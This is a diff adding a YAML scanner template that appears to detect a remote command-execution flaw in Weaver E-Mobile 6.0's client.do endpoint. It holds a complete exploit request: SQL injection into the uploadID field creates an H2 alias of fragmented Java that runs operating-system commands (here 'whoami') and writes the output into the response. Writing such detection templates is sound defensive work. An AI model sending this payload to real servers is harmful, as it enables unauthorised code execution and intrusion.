@@ -1,0 +1,69 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3189
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /client.do
+    Headers: 'Content-Type: multipart/form-data; boundary=TssBoundary7361'
+    PostData: "--TssBoundary7361\r\nContent-Disposition: form-data; name=\"method\"\r\n\r\ngetupload\r\n--TssBoundary7361\r\nContent-Disposition: form-data; name=\"uploadID\"\r\n\r\n1';CREATE ALIAS if not exists MzSNqKsZTagmf AS CONCAT('void e(String cmd) t','hrows java.lang.Exce','ption{Object current','Request = Thread.cur','rentThread().getCont','extClassLoader().loa','dClass(\"com.caucho.s','erver.dispatch.Servl','etInvocation\").getMe','thod(\"getContextRequ','est\").invoke(null);j','ava.lang.reflect.Fie','ld _responseF = curr','entRequest.getClass(',').getSuperclass().ge','tDeclaredField(\"_res','ponse\");_responseF.s','etAccessible(true);O','bject response = _re','sponseF.get(currentR','equest);java.lang.re','flect.Method getWrit','erM = response.getCl','ass().getMethod(\"get','Writer\");java.io.Wri','ter writer = (java.i','o.Writer)getWriterM.','invoke(response);wri','ter.write(\"tsstest12','3\");java.util.Scanne','r scanner = (new jav','a.util.Scanner(Runti','me.getRuntime().exec','(cmd).getInputStream','())).useDelimiter(\"','\\\\A\");writer.write(s','canner.hasNext()?sca','nner.next():\"\");}');CALL MzSNqKsZTagmf('whoami');--\r\n--TssBoundary7361--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微E-Mobile 6.0 client.do存在命令执行漏洞
+    Description: |-
+      泛微E-Mobile 6.0爆出存在命令执行漏洞的问题。现在已经确认了这个漏洞可以被攻击者利用，在某些情况下，用户的输入可能被直接传递给底层操作系统的命令执行函数，攻击者可以通过在输入中插入特殊字符或命令序列来欺骗应用程序将其作为有效命令来执行，从而获得服务器的命令执行权限。
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：公知利用特征（E-Mobile 6.0 client.do getupload→H2 CREATE ALIAS RCE，原文 PoC）：别名函数经 Resin ServletInvocation 反射拿 response.getWriter() 回写命令输出；本模板别名先固定写入 tsstest123 再回显 whoami 输出，跨平台稳定，回显即代码执行证据。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: app.name=="泛微 e-mobile OA" - 登陆页面：
+  en:
+    Name: Weaver Remote Command Execution (Echo)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Weaver
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/rk8egag5ttpuepkb
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
